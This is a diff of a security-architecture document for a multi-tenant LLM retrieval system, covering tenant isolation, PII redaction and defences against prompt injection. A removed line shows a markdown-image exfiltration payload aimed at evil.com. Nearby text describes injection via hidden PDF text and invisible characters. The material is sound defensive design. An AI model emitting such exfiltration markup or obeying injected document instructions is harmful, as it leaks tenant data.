@@ -42,7 +42,7 @@ flowchart TB
 > 2. **The tenant boundary must hold across ALL 6 surfaces**: Ingestion queues, Indices & DBs, **Redis Caches**, Retrieval filters, **Logs/Traces**, and Backups/Exports.
 
 ### Compile-Time / Structural Enforcement Pattern
-Never rely on developers remembering `WHERE tenant_id = ?`. Wrap every storage client behind a repository class whose constructor **requires** a non-null `TenantContext` object created solely by the auth middleware. Use **PostgreSQL Row-Level Security (RLS)** (`SET LOCAL app.current_tenant_id = 't_acme'`) as a hard database-level backstop. Apply RLS to every tenant-owned table, force RLS for application database roles, and add matching `USING` and `WITH CHECK` policies. An empty or missing tenant setting must deny access, not return an empty or all-tenant result.
+Never rely on developers remembering `WHERE tenant_id = ?`. Wrap every storage client behind a repository class whose constructor **requires** a non-null `TenantContext` object created by trusted authentication middleware. Use **PostgreSQL Row-Level Security (RLS)** (`SET LOCAL app.current_tenant_id = 't_acme'`) as a database-level backstop. Apply RLS to every tenant-owned table, use transaction-local settings with pooled connections, and give the application role neither table ownership nor `BYPASSRLS`/superuser privileges. Add matching `USING` and `WITH CHECK` policies. An empty or missing tenant setting must deny access.
 
 ---
 
@@ -95,13 +95,13 @@ Every vertical red line on Diagram 3/3 (Section C) is a **trust boundary** requi
 - **Encryption**: AES-256 at rest (indices, DB, object store, backups), TLS 1.3 / mTLS in transit, keys in KMS (with optional **per-tenant Customer-Managed Keys / CMKs** for crypto-shredding on tenant deletion!).
 - **Secrets**: Vault / Secrets Manager for connector credentials; automated rotation; short-lived workload identities (IRSA / Workload Identity) instead of static API keys.
 - **Privacy**: **PII detection at ingestion** (emails, SSNs, IBANs, credit cards via Presidio/regex+NER), **classification labels** (`PUBLIC`, `INTERNAL`, `CONFIDENTIAL`, `RESTRICTED`), automated **retention & right-to-be-forgotten deletion** workflows.
-- **Governance**: Immutable **audit logs** (*who queried what, which `doc_id`s were retrieved/denied, which model saw the data*), **data residency / region pinning** (`eu-central-1` data never routes to `us-east-1` LLM endpoints), and periodic **access reviews**.
+- **Governance**: Tamper-resistant **audit logs** (*who queried what, which `doc_id`s were retrieved/denied, which model saw the data*), **data residency / region pinning** (`eu-central-1` data never routes to `us-east-1` LLM endpoints), and periodic **access reviews**. Treat tenant, user, and document identifiers in telemetry as sensitive metadata and restrict access and retention.
 
 ### Mandatory Gate Before Data Reaches a Third-Party LLM
 Enforce inside your **LLM Gateway** — never inside individual app routes:
 1. **Policy routing by classification**: `RESTRICTED` / `CONFIDENTIAL` → self-hosted model (vLLM/TGI inside VPC) or private zero-retention cloud endpoint (Azure OpenAI / Bedrock / Vertex in pinned region) *only*.
-2. **Pre-egress PII redaction/masking**: Replace detected PII with reversible tokens (`<EMAIL_1>`) before sending to external APIs, restoring only for authorized display if policy permits.
-3. **Contractual controls**: Zero data retention / no training on customer data agreements, verified region endpoints, DPA compliance.
+2. **Pre-egress PII redaction/masking**: Replace detected PII with scoped tokens before sending to external APIs. Protect any token-to-value mapping and restore values only when policy explicitly permits; redaction does not by itself authorize egress.
+3. **Contractual controls**: Verify retention, training, subprocessor, and region terms, along with DPA requirements, for each approved provider and endpoint.
 4. **Hard kill switch**: Per-tenant config `allow_external_llm: false` guarantees no chunk ever leaves the VPC.
 
 ---
@@ -134,7 +134,7 @@ flowchart LR
 ### Layer Breakdown (And Realistic Expectations)
 1. **Content Scanning (Detection)**: Run injection heuristics + lightweight classifier (e.g., Lakera/Llama-Guard/PromptGuard) at *both* ingestion (flag/quarantine suspicious PDFs) and query time. Also sanitize invisible Unicode/HTML tricks (zero-width chars, white-on-white PDF text).
 2. **Instruction / Data Separation**: Wrap evidence inside strict delimiters (`<evidence source="S1">...</evidence>`) and keep system policy outside. Newer models support role separation (`system` vs `user` vs `tool/data`).
-3. **Output Validation & DLP**: Scan outgoing answers for unexpected URLs (blocks markdown-image data exfiltration like `![x](https://evil.com/steal?data=SECRET)`!), PII, and restricted strings before streaming to the client.
+3. **Output Validation & DLP**: Apply tenant policy to outbound links, embedded media, PII, and restricted strings. Block or proxy unapproved remote resources where client rendering could disclose information; URL scanning alone cannot prevent data exfiltration.
 4. **Tool Authorization (The Real Blast-Radius Stopper!)**:
    - **Assume the LLM *will* eventually be jailbroken** by a novel attack.
    - **Least-privilege tools**: Read-only by default.
